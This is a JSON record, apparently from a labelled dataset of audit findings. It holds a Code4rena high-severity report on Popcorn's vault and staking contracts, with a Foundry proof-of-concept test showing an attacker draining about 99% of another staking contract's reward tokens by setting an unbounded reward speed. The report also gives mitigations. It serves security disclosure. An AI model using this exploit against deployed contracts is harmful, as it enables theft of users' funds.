@@ -1,0 +1,86 @@
+{
+  "assignment": {
+    "category": "business_logic",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "business_logic.incorrect_accounting"
+    ],
+    "subcategory": "incorrect_accounting"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\n<https://github.com/code-423n4/2023-01-popcorn/blob/main/src/vault/VaultController.sol#L108-L110>\n\n<https://github.com/code-423n4/2023-01-popcorn/blob/main/src/vault/VaultController.sol#L483-L503> \n\n<https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L296-L315>\n\n<https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L351-L360> \n\n<https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L377-L378>\n\n<https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L390-L399>\n\n### Impact\n\nAttacker can steal 99% of the balance of a reward token of any Staking contract in the blockchain. An attacker can do this by modifying the reward speed of the target reward token.\n\nSo an attacker gets access to `changeRewardSpeed`, he will need to deploy a vault using the target Staking contract as its Staking contract. Since the Staking contract is now attached to the attacker's created vault, he can now successfully `changeRewardSpeed`. Now with `changeRewardSpeed`, attacker can set the `rewardSpeed` to any absurdly large amount that allows them to drain 99% of the balance (dust usually remains due to rounding issues) after some seconds (12 seconds in the PoC.)\n\n### Proof of Concept\n\nThis attack is made possible by the following issues:\n\n1.  Any user can deploy a Vault that uses any existing Staking contract - <https://github.com/code-423n4/2023-01-popcorn/blob/main/src/vault/VaultController.sol#L106-L108>\n2.  As long as attacker is creator of a Vault that has the target Staking contract attached to it, attacker can call `changeStakingRewardSpeeds` to modify the rewardSpeeds of any reward tokens in the target Staking contract - <https://github.com/code-423n4/2023-01-popcorn/blob/main/src/vault/VaultController.sol#L495-L501>\n3.  There are no checks for limits on the `rewardsPerSecond` value in `changeRewardSpeed` so attacker can set any amount they want - <https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L299-L314>\n4.  `changeRewardSpeed` also uses `_calcRewardsEnd` to get the new `rewardsEndTimestamp` but that calculation is faulty and the new timestamp is always longer than it's supposed to be leading to people being able to claim more rewards than they should get - <https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L351-L360>\n\nBelow is the PoC using a Foundry test:\n\n```solidity\n  function test__steal_rewards_from_any_staking_contract() public {\n    addTemplate(\"Adapter\", templateId, adapterImpl, true, true);\n    addTemplate(\"Strategy\", \"MockStrategy\", strategyImpl, false, true);\n    addTemplate(\"Vault\", \"V1\", vaultImpl, true, true);\n\n    // 1. deploy regular legit vault owned by this\n    address vault = deployVault();\n    address staking = vaultRegistry.getVault(vault).staking;\n\n    rewardToken.mint(staking, 1_000_000 ether);\n\n    vm.startPrank(bob);\n    asset.mint(bob, 10000 ether);\n    asset.approve(vault, 10000 ether);\n    IVault(vault).deposit(10000 ether, bob);\n    IVault(vault).approve(staking, 10000 ether);\n    IMultiRewardStaking(staking).deposit(9900 ether, bob);\n    vm.stopPrank();\n\n    vm.startPrank(alice);\n    // 2. deploy attacker-owned vault using the same Staking contract as legit vault\n    // alice is the attacker\n    address attackerVault = controller.deployVault(\n      VaultInitParams({\n        asset: iAsset,\n        adapter: IERC4626(address(0)),\n        fees: VaultFees({\n          deposit: 100,\n          withdrawal: 200,\n          management: 300,\n          performance: 400\n        }),\n        feeRecipient: feeRecipient,\n        owner: address(this)\n      }),\n      DeploymentArgs({ id: templateId, data: abi.encode(uint256(100)) }),\n      DeploymentArgs({ id: 0, data: \"\" }),\n      staking,\n      \"\",\n      VaultMetadata({\n        vault: address(0),\n        staking: staking,\n        creator: alice,\n        metadataCID: metadataCid,\n        swapTokenAddresses: swapTokenAddresses,\n        swapAddress: address(0x5555),\n        exchange: uint256(1)\n      }),\n      0\n    );\n\n    asset.mint(alice, 10 ether);\n    asset.approve(vault, 10 ether);\n    IVault(vault).deposit(10 ether, alice);\n    IVault(vault).approve(staking, 10 ether);\n    IMultiRewardStaking(staking).deposit(1 ether, alice);\n\n    address[] memory targets = new address[](1);\n    targets[0] = attackerVault;\n    IERC20[] memory rewardTokens = new IERC20[](1);\n    rewardTokens[0] = iRewardToken;\n    uint160[] memory rewardsSpeeds = new uint160[](1);\n    rewardsSpeeds[0] = 990_099_990 ether;\n    controller.changeStakingRewardsSpeeds(targets, rewardTokens, rewardsSpeeds);\n\n    assertGt(rewardToken.balanceOf(staking), 1_000_000 ether);\n\n    vm.warp(block.timestamp + 12);\n    MultiRewardStaking(staking).claimRewards(alice, rewardTokens);\n\n    assertGt(rewardToken.balanceOf(alice), 999_999 ether);\n    assertLt(1 ether, rewardToken.balanceOf(staking));\n    vm.stopPrank();\n  }\n```\n\nThe PoC shows that the attacker, Alice, can drain any reward token of a Staking contract deployed by a different vault owner. In this test case, Alice does the attack described above stealing a total 999,999 worth of reward tokens (99% of reward tokens owned by the Staking contract.)\nNote that the attacker can tweak the amount they stake in the contract, the reward speed they'll use, and the seconds to wait before, before claiming rewards. All of those things have an effect on the cost of the attack and how much can be drained.\n\nThe test can be run with:\n`forge test --no-match-contract 'Abstract' --match-test test__steal_rewards_from_any_staking_contract`\n\n### Tools Used\n\nVS Code, Foundry\n\n### Recommended Mitigation Steps\n\n1.  Don't allow any Vault creator to use and modify just ANY Staking contract - <https://github.com/code-423n4/2023-01-popcorn/blob/main/src/vault/VaultController.sol#L106-L108>\n2.  Add checks to limit how high `rewardsPerSecond` can be when changing rewardSpeed. Maybe make it so that it takes a minimum of 1 month (or some other configurable period) for rewards to be distributed. - <https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L299-L314>\n3.  Fix calcRewardsEnd to compute the correct rewardsEndTimestamp by taking into account total accrued rewards until that point in time - <https://github.com/code-423n4/2023-01-popcorn/blob/main/src/utils/MultiRewardStaking.sol#L351-L360>\n\n**[RedVeil (Popcorn) confirmed](https://github.com/code-423n4/2023-01-popcorn-findings/issues/263)** \n\n***\n\n",
+    "contest_id": "211",
+    "contest_link": "https://code4rena.com/reports/2023-01-popcorn",
+    "contest_prize_txt": "$90,500 USDC",
+    "finders_count": 1,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 5,
+    "github_link": "https://github.com/code-423n4/2023-01-popcorn-findings/issues/263",
+    "id": "21994",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "gjaldon"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Access Control"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Deposit/Reward tokens"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Business Logic"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "900",
+    "protocol_name": "Popcorn",
+    "protocols_protocol": {
+      "name": "Popcorn",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield"
+          },
+          "score": 1
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Staking Pool"
+          },
+          "score": 1
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-09-attacker-can-steal-99-of-total-balance-from-any-reward-token-in-any-staking-contract-code4rena-popcorn-popcorn-contest-git",
+    "source_link": "https://code4rena.com/reports/2023-01-popcorn",
+    "sponsor_link": "",
+    "sponsor_name": "Popcorn",
+    "summary": "\nThis bug report is about an attack that allows an attacker to steal 99% of the balance of a reward token of any Staking contract in the blockchain. The attack is made possible by four issues: any user can deploy a Vault that uses any existing Staking contract, the attacker can call `changeStakingRewardSpeeds` to modify the reward speeds of any reward tokens in the target Staking contract, there are no checks for limits on the `rewardsPerSecond` value in `changeRewardSpeed`, and `changeRewardSpeed` uses `_calcRewardsEnd` to get the new `rewardsEndTimestamp` but that calculation is faulty and the new timestamp is always longer than it's supposed to be leading to people being able to claim more rewards than they should get. \n\nThe bug report includes a Proof of Concept (PoC) using Foundry test. The PoC shows that the attacker, Alice, can drain any reward token of a Staking contract deployed by a different vault owner. In this test case, Alice does the attack described above stealing a total 999,999 worth of reward tokens (99% of reward tokens owned by the Staking contract).\n\nThe recommended mitigation steps are to not allow any Vault creator to use and modify just ANY Staking contract, add checks to limit how high `rewardsPerSecond` can be when changing rewardSpeed, and fix calcRewardsEnd to compute the correct rewardsEndTimestamp by taking into account total accrued rewards until that point in time. RedVeil (Popcorn) has confirmed the bug report.",
+    "title": "[H-09] Attacker can steal 99% of total balance from any reward token in any Staking contract"
+  }
+}
